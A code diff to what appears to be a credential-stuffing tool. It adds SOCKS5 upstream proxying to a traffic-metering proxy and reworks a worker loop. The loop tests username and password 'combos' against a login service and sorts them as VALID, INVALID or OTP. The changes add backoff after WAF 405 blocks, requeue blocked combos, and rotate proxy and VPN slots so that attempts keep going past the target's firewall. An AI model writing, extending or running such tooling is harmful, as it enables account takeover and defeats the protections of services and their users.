@@ -15,6 +15,7 @@ import datetime
 from collections import deque
 import gc
 import hashlib
+import ipaddress
 import json
 import math
 import os
@@ -26,6 +27,7 @@ import shutil
 import signal
 import socket
 import ssl
+import struct
 import subprocess
 import sys
 import threading
@@ -5755,11 +5757,27 @@ class _LocalMeteringProxy:
     def _parse_upstream(raw_url: str) -> dict | None:
         p = parse_proxy(raw_url)
         if not p or not p.get('server'):
+            try:
+                sp = urllib.parse.urlsplit((raw_url or '').strip())
+                sch = (sp.scheme or '').lower()
+                if sch in ('socks5', 'socks5h', 'http', 'https') and sp.hostname:
+                    def_p = 1080 if sch in ('socks5', 'socks5h') else (443 if sch == 'https' else 80)
+                    h_raw = sp.hostname.strip()
+                    h_fmt = f"[{h_raw}]" if ':' in h_raw else h_raw
+                    p = {
+                        'server': f"{sch}://{h_fmt}:{int(sp.port or def_p)}",
+                        'username': urllib.parse.unquote(sp.username) if sp.username is not None else '',
+                        'password': urllib.parse.unquote(sp.password) if sp.password is not None else '',
+                    }
+            except Exception:
+                p = None
+        if not p or not p.get('server'):
             return None
         u = urllib.parse.urlsplit(p['server'])
         scheme = (u.scheme or 'http').lower()
         host = (u.hostname or '').strip()
-        port = u.port or (443 if scheme == 'https' else 80)
+        def_port = 1080 if scheme in ('socks5', 'socks5h') else (443 if scheme == 'https' else 80)
+        port = u.port or def_port
         if not host:
             return None
         usr = p.get('username') or ''
@@ -5768,7 +5786,15 @@ class _LocalMeteringProxy:
         if usr or pwd:
             tok = base64.b64encode(f"{usr}:{pwd}".encode('utf-8')).decode('ascii')
             auth_hdr = f"Proxy-Authorization: Basic {tok}\r\n"
-        return {'scheme': scheme, 'host': host, 'port': int(port), 'auth_hdr': auth_hdr, 'raw': raw_url}
+        return {
+            'scheme': scheme,
+            'host': host,
+            'port': int(port),
+            'user': usr,
+            'pass': pwd,
+            'auth_hdr': auth_hdr,
+            'raw': raw_url,
+        }
 
     async def start(self) -> int:
         if self._server is None:
@@ -5876,6 +5902,101 @@ class _LocalMeteringProxy:
             stats['bytes_rx'] = self.rx_bytes
             stats['bytes_used'] = self.tx_bytes + self.rx_bytes
 
+    async def _dial_socks5_upstream(
+        self, up: dict, t_host: str, t_port: int, host_key: str
+    ) -> tuple[asyncio.StreamReader | None, asyncio.StreamWriter | None, bytes | None]:
+        """Dial target through an upstream SOCKS5 (RFC 1928 + RFC 1929) proxy and meter handshake bytes."""
+        up_r, up_w = await asyncio.wait_for(asyncio.open_connection(up['host'], up['port']), timeout=12.0)
+        try:
+            usr = up.get('user') or ''
+            pwd = up.get('pass') or ''
+            has_creds = bool(usr or pwd)
+            greeting = b'\x05\x01\x02' if has_creds else b'\x05\x01\x00'
+            up_w.write(greeting)
+            await up_w.drain()
+            self._add_tx(len(greeting), host_key)
+
+            sel = await asyncio.wait_for(up_r.readexactly(2), timeout=12.0)
+            self._add_rx(len(sel), host_key)
+            if sel[0] != 5:
+                up_w.close()
+                return None, None, b'HTTP/1.1 502 Bad Gateway\r\nConnection: close\r\n\r\n'
+            method = sel[1]
+            if method == 0x02:
+                if not has_creds:
+                    self.upstream_407s = getattr(self, 'upstream_407s', 0) + 1
+                    dbg(f"meter upstream SOCKS5 auth required (no creds -> {host_key})")
+                    up_w.close()
+                    return None, None, b'HTTP/1.1 407 Proxy Authentication Required\r\nConnection: close\r\n\r\n'
+                ub = usr.encode('utf-8')
+                pb = pwd.encode('utf-8')
+                if len(ub) > 255 or len(pb) > 255:
+                    raise ValueError("SOCKS5 credentials exceed 255 bytes")
+                auth_pkt = b'\x01' + bytes([len(ub)]) + ub + bytes([len(pb)]) + pb
+                up_w.write(auth_pkt)
+                await up_w.drain()
+                self._add_tx(len(auth_pkt), host_key)
+                aresp = await asyncio.wait_for(up_r.readexactly(2), timeout=12.0)
+                self._add_rx(len(aresp), host_key)
+                if aresp[0] != 1 or aresp[1] != 0:
+                    self.upstream_407s = getattr(self, 'upstream_407s', 0) + 1
+                    dbg(f"meter upstream SOCKS5 auth 407 ({host_key})")
+                    up_w.close()
+                    return None, None, b'HTTP/1.1 407 Proxy Authentication Required\r\nConnection: close\r\n\r\n'
+            elif method == 0xFF:
+                self.upstream_407s = getattr(self, 'upstream_407s', 0) + 1
+                dbg(f"meter upstream SOCKS5 auth rejected 0xFF ({host_key})")
+                up_w.close()
+                return None, None, b'HTTP/1.1 407 Proxy Authentication Required\r\nConnection: close\r\n\r\n'
+            elif method != 0x00:
+                up_w.close()
+                return None, None, b'HTTP/1.1 502 Bad Gateway\r\nConnection: close\r\n\r\n'
+
+            clean_host = (t_host or '').strip().strip('[]')
+            try:
+                ip_obj = ipaddress.ip_address(clean_host)
+                addr_part = (b'\x01' if ip_obj.version == 4 else b'\x04') + ip_obj.packed
+            except ValueError:
+                hb = clean_host.encode('idna')
+                if not hb or len(hb) > 255:
+                    raise ValueError("Invalid target hostname for SOCKS5")
+                addr_part = b'\x03' + bytes([len(hb)]) + hb
+            req_pkt = b'\x05\x01\x00' + addr_part + struct.pack('!H', int(t_port))
+            up_w.write(req_pkt)
+            await up_w.drain()
+            self._add_tx(len(req_pkt), host_key)
+
+            rep = await asyncio.wait_for(up_r.readexactly(4), timeout=15.0)
+            self._add_rx(len(rep), host_key)
+            if rep[0] != 5:
+                up_w.close()
+                return None, None, b'HTTP/1.1 502 Bad Gateway\r\nConnection: close\r\n\r\n'
+            atyp = rep[3]
+            if atyp == 1:
+                bnd = await asyncio.wait_for(up_r.readexactly(6), timeout=15.0)
+                self._add_rx(len(bnd), host_key)
+            elif atyp == 3:
+                ln_b = await asyncio.wait_for(up_r.readexactly(1), timeout=15.0)
+                self._add_rx(1, host_key)
+                bnd = await asyncio.wait_for(up_r.readexactly(ln_b[0] + 2), timeout=15.0)
+                self._add_rx(len(bnd), host_key)
+            elif atyp == 4:
+                bnd = await asyncio.wait_for(up_r.readexactly(18), timeout=15.0)
+                self._add_rx(len(bnd), host_key)
+            else:
+                up_w.close()
+                return None, None, b'HTTP/1.1 502 Bad Gateway\r\nConnection: close\r\n\r\n'
+            if rep[1] != 0:
+                up_w.close()
+                return None, None, b'HTTP/1.1 502 Bad Gateway\r\nConnection: close\r\n\r\n'
+            return up_r, up_w, None
+        except Exception:
+            try:
+                up_w.close()
+            except Exception:
+                pass
+            raise
+
     def _on_client(self, reader: asyncio.StreamReader, writer: asyncio.StreamWriter) -> None:
         t = asyncio.create_task(self._handle_client(reader, writer))
         self._tasks.add(t)
@@ -5950,32 +6071,45 @@ class _LocalMeteringProxy:
                     up_r, up_w = None, None
                     direct_cdn = False
             if not direct_cdn:
-                up_ssl = ssl.create_default_context() if up.get('scheme') == 'https' else None
-                up_r, up_w = await asyncio.wait_for(asyncio.open_connection(up['host'], up['port'], ssl=up_ssl), timeout=12.0)
-            wset = self._slot_writers.setdefault(slot_u, set())
-            wset.add(writer)
-            wset.add(up_w)
-            if not direct_cdn:
                 hb_rec = self.host_bytes.get(t_host_key)
                 if hb_rec is None:
                     hb_rec = {'tx': 0, 'rx': 0, 'n': 0}
                     self.host_bytes[t_host_key] = hb_rec
                 hb_rec['n'] += 1
-                c_req = f"CONNECT {target} HTTP/1.1\r\nHost: {target}\r\n{up['auth_hdr']}Proxy-Connection: keep-alive\r\n\r\n".encode('latin-1')
-                up_w.write(c_req)
-                await up_w.drain()
-                self._add_tx(len(c_req), t_host_key)
-                up_head = await asyncio.wait_for(up_r.readuntil(b'\r\n\r\n'), timeout=15.0)
-                self._add_rx(len(up_head), t_host_key)
-                status_ln = up_head.split(b'\r\n', 1)[0]
-                sp_st = status_ln.split(None, 2)
-                if len(sp_st) < 2 or sp_st[1] != b'200':
-                    if len(sp_st) >= 2 and sp_st[1] == b'407':
-                        self.upstream_407s = getattr(self, 'upstream_407s', 0) + 1
-                        dbg(f"meter upstream CONNECT 407 ({slot_u} -> {t_host_key})")
-                    writer.write(status_ln + b'\r\nConnection: close\r\n\r\n')
-                    await writer.drain()
-                    return
+                if up.get('scheme') in ('socks5', 'socks5h'):
+                    up_r, up_w, err_resp = await self._dial_socks5_upstream(up, t_host, t_port, t_host_key)
+                    if err_resp is not None:
+                        writer.write(err_resp)
+                        await writer.drain()
+                        return
+                    wset = self._slot_writers.setdefault(slot_u, set())
+                    wset.add(writer)
+                    wset.add(up_w)
+                else:
+                    up_ssl = ssl.create_default_context() if up.get('scheme') == 'https' else None
+                    up_r, up_w = await asyncio.wait_for(asyncio.open_connection(up['host'], up['port'], ssl=up_ssl), timeout=12.0)
+                    wset = self._slot_writers.setdefault(slot_u, set())
+                    wset.add(writer)
+                    wset.add(up_w)
+                    c_req = f"CONNECT {target} HTTP/1.1\r\nHost: {target}\r\n{up['auth_hdr']}Proxy-Connection: keep-alive\r\n\r\n".encode('latin-1')
+                    up_w.write(c_req)
+                    await up_w.drain()
+                    self._add_tx(len(c_req), t_host_key)
+                    up_head = await asyncio.wait_for(up_r.readuntil(b'\r\n\r\n'), timeout=15.0)
+                    self._add_rx(len(up_head), t_host_key)
+                    status_ln = up_head.split(b'\r\n', 1)[0]
+                    sp_st = status_ln.split(None, 2)
+                    if len(sp_st) < 2 or sp_st[1] != b'200':
+                        if len(sp_st) >= 2 and sp_st[1] == b'407':
+                            self.upstream_407s = getattr(self, 'upstream_407s', 0) + 1
+                            dbg(f"meter upstream CONNECT 407 ({slot_u} -> {t_host_key})")
+                        writer.write(status_ln + b'\r\nConnection: close\r\n\r\n')
+                        await writer.drain()
+                        return
+            else:
+                wset = self._slot_writers.setdefault(slot_u, set())
+                wset.add(writer)
+                wset.add(up_w)
             writer.write(b'HTTP/1.1 200 Connection Established\r\n\r\n')
             await writer.drain()
 
@@ -6879,10 +7013,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 if cur_proxy_info:
                     pk_init = _proxy_key(cur_proxy_info)
                     _PROXY_FAILS[pk_init] = _PROXY_FAILS.get(pk_init, 0) + 5
-                    if _is_metered_slot_url(cur_proxy_info):
-                        if _VPNPOOL_CFG.get('api_lease_id'):
-                            _maybe_rotate_vpnpool_slot(cur_proxy_info, force=True, reason='waf_blocked')
-                    elif _can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk_init]):
+                    if not _is_metered_slot_url(cur_proxy_info) and _can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk_init]):
                         _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_blocked')
                 return False
         if not has_pwd:
@@ -7037,6 +7168,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
     async def _tab_loop(tab_idx: int):
         nonlocal ctx_accts, ctx_waf_hits, ctx_ok_streak, inflight_tabs, tab0_done, cur_browser, ctx_gen, recovering
         p2_miss = 0
+        consec_405 = 0
         try:
           while True:
             if wave_limit and _checked_plus_pending() >= wave_limit:
@@ -7190,6 +7322,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     err_msg = str(res_data.get('message', ''))
 
                     if kind in ('VALID', 'INVALID', 'OTP', 'UNKNOWN'):
+                        consec_405 = 0
                         if kind in ('VALID', 'OTP'):
                             await _clear_otp_form(p_tab)
                             if vpn_coord and kind in ('VALID', 'OTP', 'INVALID'):
@@ -7354,6 +7487,12 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     # ponytail: don't double-count full t_try when WAF/proxy wait already recorded its seconds
                     if kind != 'WAF' and err_msg not in ('timeout_waiting_response', 'PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED'):
                         _PERF.record_stall('retry', max(0.5, time.monotonic() - t_try))
+                    if kind == 'WAF' and err_msg in ('waf_ip_blocked', 'waf_post_405'):
+                        consec_405 += 1
+                        _bo_405_s = min(8.0, min(8.0, 1.5 * (2 ** (consec_405 - 2))) * random.uniform(0.8, 1.2)) if consec_405 >= 2 else 0.0
+                    else:
+                        consec_405 = 0
+                        _bo_405_s = 0.0
                     if _acct_retries[retry_key] > _max_ret:
                         _acct_retries.pop(k_id, None)
                         _acct_retries.pop(px_k_id, None)
@@ -7384,13 +7523,12 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             _bump = 5 if _is_waf_blk else (3 if (_is_px_exh or _is_hard_waf) else 1)
                             _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + _bump
                             _rot_thr = 3 if (_is_px_tr or _is_waf_blk or _is_hard_waf) else 5
-                            if _PROXY_FAILS[pk] >= _rot_thr:
-                                if _is_metered_slot_url(cur_proxy_info):
-                                    if _is_waf_blk and _VPNPOOL_CFG.get('api_lease_id'):
-                                        _maybe_rotate_vpnpool_slot(cur_proxy_info, force=True, reason='waf_blocked')
-                                elif ((_can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]) if _is_waf_blk else False) or _is_px_tr or _usable_gw_slot_count(pool) > 1):
+                            if _PROXY_FAILS[pk] >= _rot_thr and not _is_metered_slot_url(cur_proxy_info):
+                                if ((_can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]) if _is_waf_blk else False) or _is_px_tr or _usable_gw_slot_count(pool) > 1):
                                     _rot_reason = 'waf_blocked' if _is_waf_blk else ('waf' if kind in ('WAF', 'RATE') else 'bad')
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info, force=_is_px_exh, reason=_rot_reason)
+                        if _bo_405_s > 0.0:
+                            await asyncio.sleep(_bo_405_s)
                         if kind in ('WAF', 'RATE') or res_data.get('proxy_407') or err_msg in ('PROXY_HTTP_ERR', '407_TRAFFIC_EXHAUSTED', 'timeout_waiting_response') or any(k in err_msg for k in ('TUNNEL', 'PROXY', 'CONNECTION_FAILED')):
                             try:
                                 await _recover_ctx(my_gen, 'rotate')
@@ -7412,15 +7550,19 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             stats['waf_blocked'] += 1
                             _PERF.on_outcome('WAF_BLK', 0.0)
                             _PERF.record_stall('waf_blk', 2.0)
+                        combo_q.put_nowait((u, pw))
+                        requeued = True
+                        combo_q.task_done()
+                        done_item = True
+                        if _bo_405_s > 0.0:
+                            await asyncio.sleep(_bo_405_s)
                         if cur_proxy_info:
                             pk = _proxy_key(cur_proxy_info)
                             _PROXY_WAF_STREAK[pk] = _PROXY_WAF_STREAK.get(pk, 0) + 1
                             if _is_waf_blk:
                                 _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 5
                                 if _is_metered_slot_url(cur_proxy_info):
-                                    if _VPNPOOL_CFG.get('api_lease_id'):
-                                        _PROXY_WAF_STREAK[pk] = 0
-                                        _maybe_rotate_vpnpool_slot(cur_proxy_info, force=True, reason='waf_blocked')
+                                    _PROXY_WAF_STREAK[pk] = 0
                                 elif _can_rotate_waf_blocked(pool, fails=_PROXY_FAILS[pk]):
                                     _PROXY_WAF_STREAK[pk] = 0
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_blocked')
@@ -7444,10 +7586,6 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf')
                         did_vpn = (await vpn_coord.on_waf_or_rate(seen_vpn_ep, 'WAF', browser_state, stats)) if (vpn_coord and _acct_retries[retry_key] in (1, 3)) else False
                         waf_mode = 'rotate' if _should_rotate_waf_ctx(did_vpn, (_hard_waf or _is_waf_blk or _repeat_405), ctx_waf_hits, _acct_retries[retry_key], len(pool)) else 'waf_refresh'
-                        combo_q.put_nowait((u, pw))
-                        requeued = True
-                        combo_q.task_done()
-                        done_item = True
                         # Throttle reopening Chrome on a held 405-blocked lone slot while awaiting rotation/recovery
                         if _waf_blk_deferred and len(pool) > 1 and not _VPNPOOL_CFG.get('api_lease_dead'):
                             if _has_gw_slot_in_state(pool, rotating=True, dead=False):
